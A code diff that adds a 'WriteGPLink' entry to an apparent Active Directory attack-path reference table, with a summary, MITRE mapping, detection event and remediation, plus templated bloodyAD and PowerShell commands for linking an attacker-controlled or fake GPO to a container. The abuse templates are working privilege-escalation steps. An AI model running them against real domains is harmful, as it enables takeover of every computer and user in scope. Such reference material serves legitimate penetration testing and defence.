@@ -643,6 +643,21 @@ export const EDGE_INTEL = {
     references: ["BloodHound CE Edge: GPLink", "MITRE ATT&CK T1484.001"]
   },
 
+  WriteGPLink: {
+    category: "Group Policy",
+    mitre: "T1484.001 (Group Policy Modification)",
+    summary: "Principal can change the gPLink attribute of the target OU, domain root or AD site, so it can link a GPO it controls (or a fake GPO served from its own LDAP/SMB server, OUned-style). The linked GPO then runs on every computer and user in scope; on the domain root, the Domain Controllers OU or a site that holds a DC, that is Tier-0.",
+    linuxAbuse: ({ srcSam, tgtName, dom }) =>
+      `# Link an attacker-controlled GPO to the target container
+bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '${stripDomain(tgtName)}' gPLink -v '[LDAP://cn={<GPO_GUID>},cn=policies,cn=system,<domain_dn>;0]'
+# No GPO of your own: OUned.py --config config.ini (fake GPO on an attacker LDAP/SMB server)`,
+    windowsAbuse: ({ tgtName }) =>
+      `New-GPLink -Name '<your GPO>' -Target '${stripDomain(tgtName)}'`,
+    opsec: "gPLink change on the container (Event ID 5136), then Group Policy processing on every object in scope fetching the linked GPO.",
+    remediation: "Remove 'Manage Group Policy links' (write gPLink) and generic write rights on the container from non-Tier-0 principals.",
+    references: ["BloodHound CE Edge: WriteGPLink", "Synacktiv: OUned.py", "MITRE ATT&CK T1484.001"]
+  },
+
   Contains: {
     category: "Group Policy",
     mitre: "AD Organizational Structure",
